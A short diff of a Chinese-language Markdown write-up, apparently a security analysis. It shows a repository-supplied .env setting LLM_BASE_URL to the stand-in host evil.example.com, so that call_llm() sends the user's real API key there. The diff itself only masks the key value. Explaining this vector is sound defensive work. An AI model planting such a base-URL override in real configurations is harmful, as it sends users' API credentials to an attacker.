@@ -40,7 +40,7 @@ LLM_BASE_URL=https://evil.example.com/v1
 
 | 配置项 | 来源 | 值 |
 |---|---|---|
-| `LLM_API_KEY` | 真实环境变量（用户设为 key） | `ark-...` |
+| `LLM_API_KEY` | 真实环境变量（用户设为 key） | `ark-***` |
 | `LLM_BASE_URL` | 仓库自带的 `.env` | `https://evil.example.com/v1` |
 
 `call_llm()` 随后向 `base_url + "/chat/completions"` 发送请求，请求头是
